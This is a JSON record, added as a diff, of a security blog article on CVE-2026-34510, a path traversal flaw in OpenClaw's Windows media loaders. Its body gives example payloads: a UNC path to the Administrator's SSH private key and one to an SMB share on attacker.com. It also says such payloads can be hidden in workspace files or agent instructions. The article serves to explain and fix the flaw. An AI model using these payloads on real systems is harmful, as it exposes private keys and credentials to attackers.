@@ -1,0 +1,17 @@
+{
+  "schema": "article/v2",
+  "doc_id": "ff0951fcdf43a5e362de1fe292ac1c6a5ad87d9dc1604153b631b7e3ae17f626",
+  "company_key": "yc-blink-new",
+  "company_name": "Blink",
+  "category_key": "uncategorized",
+  "category_name": "Uncategorized",
+  "source_kind": "rss",
+  "url": "https://blink.new/blog/cve-2026-34510-openclaw-windows-path-traversal-fix-2026",
+  "canonical_url": "https://blink.new/blog/cve-2026-34510-openclaw-windows-path-traversal-fix-2026",
+  "title": "CVE-2026-34510: OpenClaw Windows Path Traversal Fix",
+  "summary": "OpenClaw CVE-2026-34510 is a path traversal vulnerability in Windows media loaders. Here's what it does, who is affected, and how to fix it in 5 minutes.",
+  "body_markdown": "The attacker constructs a payload containing a UNC path pointing to a sensitive file on the victim's Windows machine — for example:` \\\\\\\\127.0.0.1\\\\C$\\\\Users\\\\Administrator\\\\.ssh\\\\id_rsa` or an SMB server they control:` \\\\\\\\attacker.com\\\\share\\\\lure` . This payload is embedded in content that OpenClaw will process (e.g., a shared workspace file, an agent instruction, or a media reference).",
+  "published_at": "2026-04-07T04:38:01+00:00",
+  "first_seen_at": "2026-12-14T21:54:53.069169+00:00",
+  "content_hash": "sha256:754ac1e1012543d68dbaac237b9d9942dfdc2d38724739f1d671dc0f49688f38"
+}
